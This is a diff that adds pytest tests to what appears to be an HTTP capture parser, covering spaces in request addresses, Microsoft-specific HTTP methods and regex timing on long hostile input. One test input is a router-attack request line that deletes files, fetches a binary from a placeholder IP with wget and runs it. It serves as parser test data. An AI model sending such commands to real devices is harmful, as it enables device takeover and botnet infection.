@@ -7,6 +7,7 @@ listed without a status, never with the status of another one.
 from __future__ import annotations
 
 import random
+import time
 from pathlib import Path
 from typing import Optional
 
@@ -429,3 +430,38 @@ def test_no_request_has_the_answer_to_another(damage: str) -> None:
         elif damage == "one direction late":
             assert dict(found).keys() == codes.keys()
     assert listed_codes > 500
+
+
+@pytest.mark.parametrize("line, uri", [
+    ("GET /shell?cd+/tmp;rm+-rf+*;wget+ http://192.0.2.7/arm;sh+/tmp/arm HTTP/1.1", "/shell?cd+/tmp;rm+-rf+*;wget+ http://192.0.2.7/arm;sh+/tmp/arm"),
+    ("GET /a b  c\td HTTP/1.0", "/a b  c\td"), ("GET /cgi-bin/x?" + "a b " * 15 + "c HTTP/1.1", "/cgi-bin/x?" + "a b " * 15 + "c"),
+])
+def test_blanks_in_an_address(wire: Wire, line: str, uri: str) -> None:
+    """Attacks on cameras and routers leave them in, and servers take it."""
+    wire.client(line.encode() + b"\r\nHost: 127.0.0.1\r\n\r\n")
+    wire.server(answer(200))
+    wire.client(get("/2"))
+    wire.server(answer(404))
+    assert wire.codes() == [(uri, 200), ("/2", 404)]
+
+
+def test_a_sentence_is_no_request(wire: Wire) -> None:
+    wire.client(b"search for the HTTP/1.1 text, get on with HTTP/1.1\r\nand so on\r\n\r\n")
+    assert wire.codes() == []
+
+
+@pytest.mark.parametrize("method", ["BITS_POST", "CCM_POST", "RPC_IN_DATA", "RPC_OUT_DATA"])
+def test_methods_that_microsoft_made_up(wire: Wire, method: str) -> None:
+    wire.client(get("/x", method))
+    wire.server(answer(200))
+    summary = wire.summary()
+    assert [(row.method, row.uri, row.response_code) for row in summary.requests] == [(method, "/x", 200)]
+
+
+def test_hostile_text_is_read_in_time() -> None:
+    from pcapper.files import _HTTP_MESSAGE_RE
+
+    for text in ("GET /a " * 60_000, ("GET /" + "x " * 18) * 10_000, "GET /" + "a" * 400_000, "GET /a" + "\t" * 400_000, "A" * 400_000):
+        begin = time.perf_counter()
+        assert webrequests._MESSAGE_RE.search(text) is None and _HTTP_MESSAGE_RE.search(text.encode()) is None
+        assert time.perf_counter() - begin < 3
